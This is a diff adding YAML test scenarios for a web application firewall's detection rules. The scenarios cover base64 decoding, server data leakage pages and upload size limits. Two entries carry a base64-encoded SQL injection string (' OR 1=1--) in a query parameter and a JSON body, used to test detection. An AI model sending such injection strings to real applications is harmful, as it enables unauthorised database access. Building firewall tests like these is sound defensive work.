+  notes: existing scenario shape (base64-decoding/02); payload is already base64
+- leaf: base64-decoding-parameters
+  name: sqli-in-query
+  kind: enables-detection
+  place: query
+  param: q
+  payload: JyBPUiAxPTEtLQ==
+  skip: [base64, base64-filler]
+  notes: existing scenario shape (base64-decoding/01); payload is already base64
+- leaf: base64-decoding-body
+  name: sqli-in-json
+  kind: enables-detection
+  place: json
+  param: payload
+  payload: JyBPUiAxPTEtLQ==
+  skip: [base64, base64-filler]
+  notes: existing scenario shape (base64-decoding/03); payload is already base64
+- leaf: base64-decoding-flood
+  name: 55-values
+  place: raw
+  request:
+    path: /api
+    gen: "b64-flood:55"
+  notes: existing scenario shape (base64-decoding/06); limit is 50 decoded values
+- leaf: server-data-leakage-directory-listing
+  name: index-of
+  place: response
+  response:
+    status: 200
+    body: "<html><head><title>Index of /pub</title></head><body><h1>Index of /pub</h1></body></html>"
+  notes: rule 950130 pattern
+- leaf: server-data-leakage-cgi-source
+  name: perl-shebang
+  place: response
+  response:
+    status: 200
+    headers: {Content-Type: text/plain}
+    body: "#!/usr/bin/perl\nprint \"hello\";"
+  notes: rule 950140 pattern, a body that starts with a shebang line
+- leaf: iis-data-leakage-availability-errors
+  name: crashed-server
+  place: response
+  response:
+    status: 200
+    body: "<h1>internal server error</h1><h2>part of the server has crashed or it has a configuration error.</h2>"
+  notes: rule 954110 pattern
+- leaf: file-upload-limits-max-total-size
+  name: files-65512-bytes
+  place: raw
+  request:
+    method: POST
+    path: /
+    headers: ["Content-Type: multipart/form-data; boundary=--------111111"]
+    body: |
+      ----------111111
+      Content-Disposition: form-data; name="bigfile"; filename="file=.txt"
+      Content-Type: text/plain
+
+      {{ "1" | repeat 65512 }}
+      ----------111111--
+  notes: corpus 920410-1, with the filler written as a repeat
